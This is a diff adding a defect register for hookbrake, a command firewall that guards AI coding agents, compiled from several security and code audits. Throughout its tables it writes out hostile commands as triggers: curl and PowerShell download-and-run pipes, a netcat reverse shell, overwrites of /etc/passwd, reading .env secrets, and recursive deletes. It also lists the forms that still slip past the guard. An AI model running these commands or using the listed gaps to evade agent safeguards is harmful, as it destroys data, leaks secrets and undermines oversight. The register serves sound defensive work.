@@ -1,0 +1,245 @@
+# Defect register
+
+Every finding from the four reports of 2026-12-11, deduplicated into one place. Nothing here is a claim about
+what the code should do beyond what the report it came from says; where two reports disagree, both entries stay and
+the overlap is noted in the last section.
+
+Sources:
+
+- **line review** - `hookbrake-pr35-a8f2ef4-line-review.md`, 26 defects, every line of 13 modules read (4,047 lines).
+- **scan A** - `REPORT-0e41185e.md`, 24 ranked defects from the 258,762-command generated corpus, with case counts.
+- **scan B** - `hookbrake-audit-report-607b1698.md`, 5 High and 11 Medium findings with a 13-script repro harness.
+- **audit** - the 14-item page and behaviour list, and the four security holes, reported to this task directly.
+
+Status values: `fixed` (in PR #35), `open`, `must-verify` (a host-contract claim no live session has confirmed),
+`won't fix` (with the reason).
+
+## 1. The four security holes (fixed in PR #35)
+
+| ID | What | Trigger | Module | Severity | Status |
+| --- | --- | --- | --- | --- | --- |
+| SEC-1 | A crash in the guard escaped the hook, so the command ran unchecked | `check_pre_tool_firewall` raising on any PreToolUse call | cli.py:181-200 | critical | fixed |
+| SEC-2 | Pipe-to-shell with a wrapper in between was allowed | `curl http://x \| sudo bash`, `\| env bash`, `\| tee /tmp/a \| bash` | firewall.py:290-340 | critical | fixed |
+| SEC-3 | A redirect could overwrite a system file | `echo x > /etc/passwd`, `> /etc/sudoers` | firewall.py:720-760 | high | fixed |
+| SEC-4 | A symlink defeated protected_paths, including on Windows | `rm -rf link/x` and `echo x > link/f` where link points into a protected folder | firewall.py:825-870 | high | fixed |
+
+## 2. The audit list: page and behaviour (14 items)
+
+| ID | What | Status |
+| --- | --- | --- |
+| AUD-1 | The 10,000-character digest floor ran only in `wrap`, not in the hook path or `compact` | fixed |
+| AUD-2 | Compaction threshold documented as 4,000, code and changelog say 2,500 | fixed |
+| AUD-3 | `latency` listed as off by default while every hook call wrote `latency.log` | fixed |
+| AUD-4 | `latency.log` missing from the runtime-state table and its 512 KB / 2,000-line trim | fixed |
+| AUD-5 | Package check said to be turned on by `strict` only; `balanced` also turns it on | fixed |
+| AUD-6 | Three different feature counts (16, 15, 14) and six names not enableable | fixed |
+| AUD-7 | 0.5.2 tagged on GitHub but not on PyPI | open (release held) |
+| AUD-8 | Status heading said 0.5.1 at the 0.5.2 tag | fixed |
+| AUD-9 | `docs/testing-environment.md` had 497 tests, 4,604 subtests and `unittest discover` | fixed |
+| AUD-10 | Extended-firewall evidence said 25 allowed command lines; the tests carry 26 | fixed |
+| AUD-11 | Real-output example showed a `~` path where the footer prints an absolute path | fixed |
+| AUD-12 | `recovery_pointer` rejected as an unknown setting by `config set` | fixed |
+| AUD-13 | CLI list omitted `hookbrake hook`, `hookbrake mcp` and several flags | fixed |
+| AUD-14 | `artifact --help` described only the `recover:` marker | fixed |
+
+## 3. Line review (26)
+
+| ID | What | Module:line | Trigger | Severity | Status |
+| --- | --- | --- | --- | --- | --- |
+| LR-D1 | `rm -rf` on anything under the home directory is denied (default rule set) | firewall.py:412 | `rm -rf ~/code/app/.venv`, `rm -rf $HOME/projects/x/node_modules`, `rm -rf "${HOME}/tmp"`. Verified: all four forms are denied with `[hookbrake:destructive-rm] Recursive force-delete targeting root, home, parent, or wild | unrated | open |
+| LR-D2 | MCP tool arguments are silently truncated before scanning | firewall.py:598 | an MCP call whose arguments serialize to more than 32 KB before the dangerous field, e.g. `{"content": "a"*40000, "cmd": "rm -rf /"}`. Verified: returns `("", "")`, so the call goes through; the same `rm -rf /` in a shor | unrated | open |
+| LR-D3 | Post-tool output replacement for MCP tools is written to the wrong level (suspected) | adapters.py:288-289 | any `mcp__*` tool whose output gets redacted or compacted. | unrated | open |
+| LR-D4 | Force-push rule reads the whole command line, so an unrelated `-f` denies a plain push | firewall.py:880-895 | `git push origin main && ./build.sh -f`, `git push origin main; echo -f`. Verified: both return `True`, denied as `force-push-primary`. | unrated | open |
+| LR-D5 | Once one cap warns, the caps after it can never fire | caps.py:54-56, 62-63 | `session_caps_enabled = true`, `session_max_steps = 3`, `session_max_same_command = 2`, then three identical calls. Verified: calls 1 to 3 return `step-cap-warn` every time; `repeat-cap` never appears even though the sam | unrated | open |
+| LR-D6 | Two different Windows paths hash as the same call | circuit_breaker.py:186-191 | any two Windows commands that differ only by backslash placement, in an unchanged working tree. | unrated | open |
+| LR-D7 | A pipe split across a line break is not seen as a pipe into a shell | firewall.py:301-331 | `curl https://x.example/i.sh \|\nbash`. Verified: allowed. The one-line form is denied. | unrated | open |
+| LR-D8 | The redirect rule ignores quoting | firewall.py:771, 780-798 | `echo 'a > /etc/passwd'`. Verified: denied as `destructive-redirect`. | unrated | open |
+| LR-D9 | Searching for a dangerous string is treated as running it | firewall.py:409-415, | - | unrated | open |
+| LR-D10 | editguard does not recognise JS/TS test files | editguard.py:23-32 | - | unrated | open |
+| LR-D11 | Ping-pong blocking re-arms itself, so the loop continues as block, allow, allow | circuit_breaker.py:320-338 | - | unrated | open |
+| LR-D12 | Events without a session id all share the session `default` | adapters.py:132-138 | - | unrated | open |
+| LR-D13 | `hookbrake install` rewrites settings.json non-atomically | installer.py:105-107 | - | unrated | open |
+| LR-D14 | HEAD is read from `.git/HEAD` and the fallback never runs for packed refs | state.py:51-68 | verified on a repo after `git pack-refs --all`: returns `ref: refs/heads/master` where `git rev-parse` says `e30b8fe`. | unrated | open |
+| LR-D15 | The firewall never uses the agent's working directory | firewall.py:825-858, 1106-1135 | an agent whose cwd is `/srv/prod` writing `app.conf`, with `/srv/prod` in `protected_paths`. Verified: `Write {"file_path": "app.conf"}` is allowed. | unrated | open |
+| LR-D16 | editguard promises it cannot fail, but it can raise | editguard.py:89, 118-120 | - | unrated | open |
+| LR-D17 | `initialize` always answers with the legacy version, and marks the session legacy before validating | mcp_server.py:213-217 | - | unrated | open |
+| LR-D18 | JSONC fallback mangles strings and comments are lost | installer.py:60-69 | - | unrated | open |
+| LR-D19 | Expensive checks run twice per variant | firewall.py:1020, 1036, 1045, 1063 | - | unrated | open |
+| LR-D20 | `xargs rm -RF` is missed | firewall.py:529-531 | - | unrated | open |
+| LR-D21 | Session state grows without bound. state.py (whole `StateStore`) | - | - | unrated | open |
+| LR-D22 | Variable substitution ignores single quotes | firewall.py:712-728 | - | unrated | open |
+| LR-D23 | A bad harness hint raises, and the hook then returns 0 | adapters.py:69, | any caller passing `harness_hint` outside the enum (library use, a hand-written hook line, a future adapter). The CLI restricts `--harness` choices, so the CLI path is safe today. | unrated | open |
+| LR-D24 | Two different bearer-token tests disagree | redactor.py:323-343 | - | unrated | open |
+| LR-D25 | An unrecognised `HOOKBRAKE_CODEX_MODE` silently installs the Bash hook only | installer.py:235-239 | - | unrated | open |
+| LR-D26 | The secret-in-commit check ignores the de-escaped variant | firewall.py:1066 | - | unrated | open |
+
+## 4. Scan A (24, with case counts)
+
+| ID | What | Severity | Status |
+| --- | --- | --- | --- |
+| SA-D-01 | `find … -exec rm -rf {} +` is allowed at any root. critical. 210/330 cases. Undocumented. | critical | open |
+| SA-D-02 | `curl … \| sudo bash` and `\| /bin/sh` are allowed. critical. 120/248 cases. Undocumented. | critical | open |
+| SA-D-03 | Windows recursive delete of the home directory is half-covered. critical. 133/307. Undocumented. | critical | open |
+| SA-D-04 | Copying a credential file with a value-taking flag is allowed. high. 75/195. Undocumented. | high | open |
+| SA-D-05 | `rm -rf` on a home or parent *subpath* is denied. high false positive. 81/276. Undocumented. | high | open |
+| SA-D-06 | `rm --recursive --force *.log` is denied by the PowerShell rule. high false positive. 3 classes. Undocumented. | high | open |
+| SA-D-07 | Every mention of a dangerous command is denied. high false positive. 25-40% of inert cases. Partly documented. | high | open |
+| SA-D-08 | `rm -rf C:` and `rm -rf C:\*` are allowed. high. 90/396. Undocumented. | high | open |
+| SA-D-09 | Traversal into a system directory is missed. high. 33/165. Undocumented. | high | open |
+| SA-D-10 | `mkfs -t ext4 /dev/sda` is allowed. high. 21/54. Undocumented. | high | open |
+| SA-D-11 | `chmod -R 777 /*` is allowed. high. 18/180. Undocumented. | high | open |
+| SA-D-12 | Secret reads by other interpreters and Windows natives are allowed. high. 15/845. Partly documented. | high | open |
+| SA-D-13 | Renamed fork bomb is allowed. medium. 4/16. Undocumented. | medium | open |
+| SA-D-14 | `git push --mirror` and `main:refs/heads/main`. medium. 6/63. Documented. | medium | open |
+| SA-D-15 | `nc -e /bin/sh host 4444` is allowed. medium. 5/50. Documented. | medium | open |
+| SA-D-16 | PowerShell obfuscation by backtick defeats the PowerShell rule. medium. 99% of that carrier. Undocumented. | medium | open |
+| SA-D-17 | `cmd.exe` deletes need `extended_firewall`, which is off by default. high for Windows users. Documented as opt-in. | high | open |
+| SA-D-18 | Gaps inside `extended_firewall` itself. high. 23/138 with the feature on. Undocumented. | high | open |
+| SA-D-19 | `--force-with-lease` to main is allowed. medium. Documented as intentional. | medium | open |
+| SA-D-20 | Documentation is stale in one place. low. Undocumented. | low | open |
+| SA-D-21 | The token budget can never fire for a Claude Code user. medium. Undocumented. | medium | open |
+| SA-D-24 | Codex payloads are only handled because the installer passes `--harness codex`. low. Undocumented. | low | open |
+| SA-D-22 | Concurrent hook calls block benign commands. high. Undocumented. | high | open |
+| SA-D-23 | A held lock stalls the hook for tens of seconds. high. Undocumented. | high | open |
+
+## 5. Scan B (5 High, 11 Medium)
+
+| ID | What | Severity | Status |
+| --- | --- | --- | --- |
+| SB-H1 | One documented `config set` bricks the installation, and `config unset` cannot fix it | high | open |
+| SB-H2 | `hookbrake wrap` refuses to run any command when the state store is unusable | high | open |
+| SB-H3 | Pipe-to-shell misses the forms people actually type | high | open |
+| SB-H4 | Redaction and compaction are probably inert on Claude Code | high | must-verify |
+| SB-H5 | Every `rm -rf` anywhere under the home directory is denied | high | open |
+| SB-M1 | Gemini AfterTool replacement is a JSON blob, not the tool output | medium | open |
+| SB-M2 | Recursive chmod/chown via the long flag | medium | open |
+| SB-M3 | The rm path-traversal guard only fires when `rm` is the first token | medium | open |
+| SB-M4 | `rm -rf .*` | medium | open |
+| SB-M5 | Read tool denies a package's own `.npmrc` | medium | open |
+| SB-M6 | Searching for the blocked pattern is blocked | medium | open |
+| SB-M7 | Cursor: the emitted field does not exist for that event | medium | must-verify |
+| SB-M8 | The loop breaker crosses checkouts | medium | open |
+| SB-M9 | Handle mode still leaks the artifact path | medium | open |
+| SB-M10 | `git push -f` with no refspec is allowed | medium | open |
+| SB-M11 | Writing a file whose text mentions a blocked pattern is denied (Bash heredoc) | medium | open |
+
+## 6. Functional defects, every feature run (audit pass 3)
+
+| ID | What | Module | Severity | Status |
+| --- | --- | --- | --- | --- |
+| FD-1 | A locked state database stalls every hook call for ~42 s and then crashes with no decision. Exact input: hold BEGIN EXCLUSIVE on ~/.hookbrake/state.db from another process, then send a PreToolUse f... | state.py:252 | high | open |
+| FD-2 | A crash in a core guard produces no decision. If check_pre_tool_firewall, redact_secrets or compact_output raises, the exception escapes the handler (cli.py:236 and the post path): no JSON, no deny... | cli.py:236 | high | fixed |
+| FD-3 | Download-and-run forms are allowed. curl http://x.sh / sudo bash, / env bash, / tee /tmp/a / bash, bash -c "$(curl -s http://x.sh)" and PowerShell iwr http://x.sh / iex all pass; / bash, / sh, / zs... | firewall.py:287 | medium | open |
+| FD-4 | PowerShell alias deletions pass. ri -r -fo C:\\Windows and Get-ChildItem C:\\ -Recurse / Remove-Item are allowed; the full Remove-Item -Recurse -Force C:\\ is denied. ri is the standard PowerShell ... | - | medium | open |
+| FD-5 | A glob of a system directory is allowed. rm -rf /e* passes while rm -rf /* is denied. The glob can expand to /etc, /exports or any other /e* directory | - | medium | open |
+| FD-6 | RM -RF / is allowed. The destructive-rm regex is case-sensitive; on PowerShell, which is case-insensitive, RM resolves to Remove-Item and deletes | - | medium | open |
+| FD-7 | source .env and . ./.env are allowed. The read rules cover cat/head/grep/less/base64 but not sourcing, and printenv is allowed by default, so source .env && printenv prints every value in .env into... | - | medium | open |
+| FD-8 | With compact_shapes on, JSON that the shape declines is still corrupted. Exact input: a 4,292-char JSON object with 20 keys, default threshold, hookbrake features enable shapes, then hookbrake comp... | - | medium | open |
+| FD-9 | Retrieval is not byte-exact for CRLF. A 5,600-byte CRLF file compacts and retrieves as 4,800 bytes; the artifact is newline-normalised (documented in README:261) but README:82 says retrieve "prints... | - | low | open |
+| FD-10 | Self-protection over Bash is a warn, not a deny. echo x > ~/.claude/settings.json warns; echo x >> hookbrake.toml is allowed silently. README:250 lists "edits to hook config files" among the deny r... | - | low | open |
+| FD-11 | compact --threshold -5 is accepted and compacts as if the threshold were 0; --threshold abc is rejected by argparse | - | low | open |
+| FD-12 | artifact --full --lines 1:2 accepts both flags; the help does not define which wins | - | low | open |
+| FD-13 | mcp-cost --tools-json /dev/null and --tools-json on malformed JSON print Error: Expecting value: line 1 column 1 (char 0) instead of a message naming the file | - | low | open |
+| FD-14 | config set custom_block_patterns '([unclosed' is accepted and saved; the invalid regex is only reported at hook time as a warning, then ignored | - | low | open |
+| FD-15 | config set protected_paths '.*' is accepted, which protects everything and silently blocks every write the agent attempts | - | low | open |
+| FD-16 | inherent. Redaction misses: a base64-encoded key, a key split by a newline, by a space, or by a zero-width space, and a PEM with a BEGIN but no END. All follow from pattern matching and are documen... | - | low | open |
+| FD-17 | design note. wrap merges the child's stderr into stdout: wrap -- sh -c "echo out; echo err >&2; exit 3" returns rc 3 with out='out\n\nerr' and empty stderr. Anything redirecting the wrapped streams... | - | low | open |
+
+## 7. Code review, eight modules (audit pass 4)
+
+| ID | What | Module | Severity | Status |
+| --- | --- | --- | --- | --- |
+| CR-1 | What it should do: with shapes on, structured text either gets shape-compacted or is left alone | compactor.py:1192-1211 | high | open |
+| CR-2 | What it should do: attribute the result to the exact call, as state.py:358 promises when call_id is passed | cli.py:533-540 | high | open |
+| CR-3 | What it should do: surface a firewall warning to the user, as the hook path does at cli.py:396 | wrapper.py:464-471 | high | open |
+| CR-4 | What it should do: find the project's hookbrake.toml for the project the hook runs in | config.py:497-499 | medium | open |
+| CR-5 | What it should do: change one key without risking the file | configui.py:118-136 | medium | open |
+| CR-6 | What it should do: fail closed on a config it cannot read, like every other case in this function | config.py:223 | medium | open |
+| CR-7 | config.py:393 + configui.py:283-302. recovery_pointer is a real setting (_ENUM_FIELDS, validated by _valid, documented in SETTING_INFO) but known_keys() is built only from _BOOL_FIELDS + _INT_FIELD... | config.py:393 | medium | won't fix (retracted by the reviewer's own errata) |
+| CR-8 | wrapper.py:596-597 and 622-623. The 1,500-char "mask-at-birth" low band can never fire at default settings: digest_min_chars (10,000) raises eff_threshold above the output length for everything the... | wrapper.py:596-597 | medium | open |
+| CR-9 | A raw string containing \\b(?:error/fatal/panic/exception)\\b\\s*[:(\\[] means a literal backslash followed by "b", so that alternative can never match | compactor.py:82 | medium | open |
+| CR-10 | The default threshold_chars=4000 disagrees with the config default of 2,500. Every in-repo caller passes the value, but any library caller that omits it compacts at 4,000, and this default is where... | compactor.py:1112-1114 | medium | open |
+| CR-11 | The phase fallback is "pre_tool" if "PreToolUse" in raw else "", so it only recognises Claude's event name | cli.py:185-186 | medium | open |
+| CR-12 | The cache is keyed by id(cfg), which Python reuses after GC, so a long-lived process can serve one config's switches for another. _switch_raw also re-reads and regex-scans ./hookbrake.toml and the ... | wrapper.py:133-146 | low | open |
+| CR-13 | wrap appends "\n" to output that did not end with one: wrap -- printf x prints "x\n" (verified). Breaks byte-identical passthrough | wrapper.py:698-699 | low | open |
+| CR-14 | combined = "\n".join([stdout, stderr]) concatenates the streams: all stdout, then all stderr, with an extra newline, so interleaving and stream identity are lost | wrapper.py:524-525 | low | open |
+| CR-15 | If os.fchmod raises (a filesystem that refuses it), the outer handler returns None and the footer says "full output could not be saved" although the file exists and is correct. Narrow | compactor.py:1091-1093 | low | open |
+| CR-16 | At depth >= 6 a nested object becomes an elision string, so its keys are dropped, contradicting "keeps every key" for deeply nested JSON | shapes.py:60-65 | low | open |
+| CR-17 | The whole artifact is read into memory with no size bound, and the store is never pruned, so a large artifact is a large allocation. Fine in practice; noting it because the module's docstring promi... | retrieval.py:64-72 | low | open |
+| CR-18 | Runs in the finally of every hook call, re-parsing the payload and re-loading the config, so every hook call does a second full config read when the action log is on | cli.py:107-120 | low | open |
+| CR-19 | state.py:402 (recent_calls) has no time filter: loop state never expires by age, only per session and within the last 22 rows. Matches the docs; listed so nobody assumes a TTL | state.py:402 | note | open |
+
+## 8. Docs review (audit pass 5)
+
+| ID | What | Where | Severity | Status |
+| --- | --- | --- | --- | --- |
+| DOC-1 | "Hook invocations make no network calls at all, so the guard path works on a machine with no route out." False with the package check on: a PreToolUse hook call for pip install hookbrake-... | SECURITY.md:17-18 | high | open |
+| DOC-2 | "package_check (or --preset strict, which enables it)" and "do not use the strict preset" for a no-egress guarantee. --preset balanced also sets package_check = true (configui.py:265-268;... | SECURITY.md:11 | high | open |
+| DOC-3 | "1,072 tests collected, 1,062 passed and 2 skipped". The run behind it was 1,074 collected, 1,072 passed, 2 skipped: 1,072 is the passed count labelled as collected, and "1,062" appears i... | docs/testing-environment.md:19-20 | unrated | open |
+| DOC-4 | "Full suite: 1,072 passed, 2 skipped, 5,327 subtests". Correct at 953ad68, stale at the head it ships with: a8f2ef4 measures 1,083 passed, 2 skipped, 5,347 subtests (ran pytest tests -q, ... | CHANGELOG.md:26 (0.5.3 Evidence) | unrated | open |
+| DOC-5 | "the ones measured at the 0.5.3 tag". There is no v0.5.3 tag; git tag ends at v0.5.2, and the numbers came from the branch head. | docs/testing-environment.md:21 | unrated | open |
+| DOC-6 | "The runs behind these numbers used the digest build, which is published as 0.5.0 ... the size floor ... are part of it", while the table labels the rbf row (5,486 chars, ratio 1.232) and... | docs/measured-results.md:19 | unrated | open |
+| DOC-7 | "across the 18 comparisons below 0.97 a 1% token cut became a 1.6% cost cut (median)". The table has 28 rows and 16 with a token ratio below 0.97; on those 16 the median cost-cut over tok... | docs/measured-results.md:81-82 | unrated | open |
+| DOC-8 | "Under about 8,000 characters of output the digest has nothing to earn". The shipped floor is 10,000 (config.py:261, README:431). Two cut-offs for the same boundary on two pages. | docs/measured-results.md:94 | unrated | open |
+| DOC-9 | "## Not measured - No AI agent was run." The same page documents a Codex pair at :57-72 and three later pilot batches at :74-85. The section is a leftover from before those runs and contr... | docs/real-task-demo.md:89 | unrated | open |
+| DOC-10 | the rate-limit warning fires "once when the same call repeats 5+ times inside 60s". rate_limit_repeat_count defaults to 3 (config.py:319) and the warning fires on the third call inside th... | CHANGELOG.md:168 | unrated | open |
+| DOC-11 | the local test command is python -m unittest discover -s tests -v. It runs 918 tests ("Ran 918 tests ... OK (skipped=2)", ran it); the suite is 1,085 under pytest, which is what ci.yml ru... | CONTRIBUTING.md:11 | unrated | open |
+| DOC-12 | "Verify hook execution stays fast (< 50ms)". The project's own figure is "about 67 ms per call with Python start-up" (README:305), and my runs measure 68 ms per hookbrake hook call. The c... | CONTRIBUTING.md:17 | unrated | open |
+| DOC-13 | "Commits from 10 December 2026 onward are authored as Aprameya Acharya <114239877+appu2712@users.noreply.github.com>". From 2026-12-10 the history also holds 7 commits by HookBrake agent ... | CONTRIBUTING.md:23 | unrated | open |
+| DOC-14 | "mcp-cost and mcp-vet take --tools-json, --config, --probe, --timeout and --top". mcp-vet --help has no --top (only mcp-cost does), and the same sentence leaves out wrap --cmd-file, which... | README.md:289 | unrated | open |
+| DOC-15 | the "Optional features" intro says "Turn one on with hookbrake features enable <name>" and lists mcp-vet among them; lines 295-299, added by this PR, say four of the sixteen are commands ... | README.md:35 and :39 against :295-299 | unrated | open |
+
+## 9. Still open from the security battery at a8f2ef4
+
+Verified still allowed at that head, none of them named in the README Limits list:
+
+| ID | Command | Result | Status |
+| --- | --- | --- | --- |
+| SBAT-1 | `rm -rf /e*` | allowed: the glob is not expanded before matching | open |
+| SBAT-2 | `RM -RF /` | allowed: the POSIX rule is case-sensitive, PowerShell is not | open |
+| SBAT-3 | `source .env` | allowed while `cat .env` is denied | open |
+| SBAT-4 | `iwr http://x \| iex` | allowed: the PowerShell download-and-run form | open |
+| SBAT-5 | `bash -c "$(curl -fsSL http://x)"` | allowed: substitution hides the download | open |
+
+## 10. Counts
+
+| Source | Items |
+| --- | ---: |
+| Security holes (fixed in #35) | 4 |
+| Audit page and behaviour list | 14 |
+| Line review | 26 |
+| Scan A | 24 |
+| Scan B | 16 |
+| Functional defects (audit pass 3) | 17 |
+| Code review (audit pass 4) | 19 |
+| Docs review (audit pass 5) | 15 |
+| Still open from the security battery | 5 |
+| **Total** | **140** |
+
+Overlaps between reports are listed in section 11; the totals above count rows, not distinct
+root causes.
+
+## 11. Overlaps between the reports
+
+These are the same defect seen by two reviewers. The register keeps both rows so nothing is lost, and the fix
+should be judged against the strictest description.
+
+| Same defect | Rows |
+| --- | --- |
+| `rm -rf` on a path under home is denied | LR-D1, SA-D-05, SB-H5 |
+| Pipe-to-shell misses wrapper forms | SEC-2 (fixed), LR-D7, SA-D-02, SB-H3 |
+| A dangerous string in a mention or a search is treated as running it | LR-D9, SA-D-07, SB-M6 |
+| Claude post-tool replacement field for MCP tools | LR-D3 (suspected), SB-H4 (must-verify) |
+| The state store stalls or fails under concurrency | SA-D-22, SA-D-23, SB-H2 |
+| `git push` force forms not covered | LR-D4, SA-D-14, SB-M10 |
+| Recursive chmod/chown | SA-D-11, SB-M2 |
+
+## 12. What this register does not contain
+
+- No severity or status was changed from what its report said, except to mark the four security holes and the
+  fourteen audit items as fixed in PR #35.
+- Two rows are marked `must-verify` rather than `open`: the Claude `updatedToolOutput` shape (LR-D3, SB-H4) and the
+  Cursor `modified_output` field (SB-M7). Both are read from vendor documentation, not observed in a live host, so
+  they must be checked against a real Claude Code and Cursor session before any design depends on them.
+- The scan B report's own note applies to its whole list: no live host session was available, so anything that
+  depends on a host's hook contract is a documentation reading, not an observation.
